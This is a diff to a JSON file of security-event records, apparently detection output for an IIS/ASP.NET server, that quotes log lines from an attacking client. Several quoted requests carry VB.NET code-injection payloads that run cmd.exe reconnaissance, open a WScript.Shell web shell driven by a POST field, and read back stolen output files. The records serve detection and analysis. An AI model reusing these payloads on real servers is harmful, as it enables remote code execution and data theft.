@@ -8,7 +8,7 @@
     "tools": "cmd.exe, taskkill",
     "tactics": "Discovery, Execution, InitialAccess",
     "transforms": null,
-    "activities": "CodeInjectionRequest, RefusedInjectionRequest",
+    "activities": "ProcessStart, CodeInjectionRequest, RefusedInjectionRequest",
     "outputs": null,
     "asks": null,
     "asked": null,
@@ -25,17 +25,17 @@
     "role": "output",
     "time": "2026-12-09T13:58:02Z",
     "intent": null,
-    "tools": "cmd.exe, whoami, hostname, ipconfig, reg, appcmd.exe, findstr, certutil, schtasks, winsvc.exe, powershell.exe, tasklist, netstat, net",
-    "tactics": "Discovery, Execution, Persistence, CommandAndControl, CredentialAccess, InitialAccess",
+    "tools": "whoami.exe, hostname.exe, cmd.exe, reg, certutil, powershell, iex, irm, powershell.exe, whoami, tasklist, netstat, net",
+    "tactics": "Discovery, Execution, CommandAndControl, CredentialAccess, InitialAccess",
     "transforms": "EncodedCommand",
-    "activities": "FileDownload, ScheduledTaskCreation, RegistryQuery, MachineKeyRead, BackupSoftwareDiscovery, CodeInjectionRequest",
+    "activities": "FileDownload, ProcessStart, RegistryQuery, MachineKeyRead, BackupSoftwareDiscovery, CodeInjectionRequest",
     "outputs": "o_k3x9qa.txt, o_m2p7vd.txt",
     "asks": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled, o_k3x9qa.txt, o_m2p7vd.txt",
     "asked": null,
     "asked_from": null,
     "asked_to": null,
     "requests": null,
-    "indicators": 8,
+    "indicators": 9,
     "intel": null,
     "note": null
   },
@@ -45,31 +45,23 @@
     "role": "other",
     "time": "2026-12-09T14:21:07Z",
     "intent": null,
-    "tools": "cmd.exe, whoami",
+    "tools": "cmd.exe",
     "tactics": "Discovery, Execution",
     "transforms": null,
-    "activities": null,
+    "activities": "ProcessStart",
     "outputs": null,
     "asks": null,
-    "asked": 2,
-    "asked_from": "2026-12-09T14:21:06Z",
+    "asked": 1,
+    "asked_from": "2026-12-09T14:21:07Z",
     "asked_to": "2026-12-09T14:21:07Z",
     "requests": [
       {
-        "time": "2026-12-09T14:21:06Z",
-        "log": "u_ex261209.log",
-        "line": 13,
-        "client": "203.0.113.77",
-        "variables": null,
-        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
-      },
-      {
         "time": "2026-12-09T14:21:07Z",
         "log": "u_ex261209.log",
-        "line": 14,
+        "line": 17,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
       }
     ],
     "indicators": null,
@@ -82,31 +74,23 @@
     "role": "other",
     "time": "2026-12-09T14:21:08Z",
     "intent": null,
-    "tools": "cmd.exe, whoami",
+    "tools": "cmd.exe",
     "tactics": "Discovery, Execution",
     "transforms": null,
-    "activities": null,
+    "activities": "ProcessStart",
     "outputs": null,
     "asks": null,
-    "asked": 2,
-    "asked_from": "2026-12-09T14:21:06Z",
+    "asked": 1,
+    "asked_from": "2026-12-09T14:21:07Z",
     "asked_to": "2026-12-09T14:21:07Z",
     "requests": [
       {
-        "time": "2026-12-09T14:21:06Z",
-        "log": "u_ex261209.log",
-        "line": 13,
-        "client": "203.0.113.77",
-        "variables": null,
-        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
-      },
-      {
         "time": "2026-12-09T14:21:07Z",
         "log": "u_ex261209.log",
-        "line": 14,
+        "line": 17,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
       }
     ],
     "indicators": null,
@@ -119,31 +103,23 @@
     "role": "other",
     "time": "2026-12-09T14:21:08Z",
     "intent": null,
-    "tools": "cmd.exe, whoami",
+    "tools": "cmd.exe",
     "tactics": "Discovery, Execution",
     "transforms": null,
-    "activities": null,
+    "activities": "ProcessStart",
     "outputs": null,
     "asks": null,
-    "asked": 2,
-    "asked_from": "2026-12-09T14:21:06Z",
+    "asked": 1,
+    "asked_from": "2026-12-09T14:21:07Z",
     "asked_to": "2026-12-09T14:21:07Z",
     "requests": [
       {
-        "time": "2026-12-09T14:21:06Z",
-        "log": "u_ex261209.log",
-        "line": 13,
-        "client": "203.0.113.77",
-        "variables": null,
-        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
-      },
-      {
         "time": "2026-12-09T14:21:07Z",
         "log": "u_ex261209.log",
-        "line": 14,
+        "line": 17,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
       }
     ],
     "indicators": null,
@@ -162,33 +138,25 @@
     "activities": null,
     "outputs": null,
     "asks": null,
-    "asked": 3,
-    "asked_from": "2026-12-09T14:21:06Z",
+    "asked": 2,
+    "asked_from": "2026-12-09T14:21:07Z",
     "asked_to": "2026-12-09T14:21:09Z",
     "requests": [
       {
-        "time": "2026-12-09T14:21:06Z",
-        "log": "u_ex261209.log",
-        "line": 13,
-        "client": "203.0.113.77",
-        "variables": null,
-        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
-      },
-      {
         "time": "2026-12-09T14:21:07Z",
         "log": "u_ex261209.log",
-        "line": 14,
+        "line": 17,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
       },
       {
         "time": "2026-12-09T14:21:09Z",
         "log": "u_ex261209.log",
-        "line": 15,
+        "line": 18,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:09Z 203.0.113.77 GET 200 /o_k3x9qa.txt"
+        "text": "2026-12-09T14:21:09Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_k3x9qa.txt\")):r.End; End Sub; ..."
       }
     ],
     "indicators": null,
@@ -214,18 +182,18 @@
       {
         "time": "2026-12-09T14:21:31Z",
         "log": "u_ex261209.log",
-        "line": 16,
+        "line": 19,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c hostname & ipconfig /all > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1\"); End Sub; Sub R(__c..."
+        "text": "2026-12-09T14:21:31Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
       },
       {
         "time": "2026-12-09T14:21:33Z",
         "log": "u_ex261209.log",
-        "line": 17,
+        "line": 20,
         "client": "203.0.113.77",
         "variables": null,
-        "text": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /o_m2p7vd.txt"
+        "text": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_m2p7vd.txt\")):r.End; End Sub; ..."
       }
     ],
     "indicators": 4,
